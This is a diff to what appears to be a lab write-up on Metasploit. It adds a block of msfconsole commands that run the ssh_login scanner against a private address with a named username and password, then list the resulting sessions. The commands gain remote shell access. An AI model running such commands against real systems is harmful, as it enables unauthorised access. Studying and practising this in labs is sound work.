@@ -12,6 +12,19 @@ Every Metasploit module ships with its own settings, and each one demands differ
 # Log in with the module
 <img width="791" height="267" alt="image" src="https://github.com/user-attachments/assets/0bb33789-37e2-4325-892b-f5487e680882" />
 
+```
+use auxiliary/scanner/ssh/ssh_login
+show options
+set RHOSTS 192.168.77.50
+set RPORT 22
+set USERNAME tcarpenter
+set PASSWORD ChamplainPickles1
+run
+sessions
+```
+
+
+<img width="1262" height="512" alt="image" src="https://github.com/user-attachments/assets/9316ef32-508d-4837-b85e-a267381b4ef1" />
 
 
 
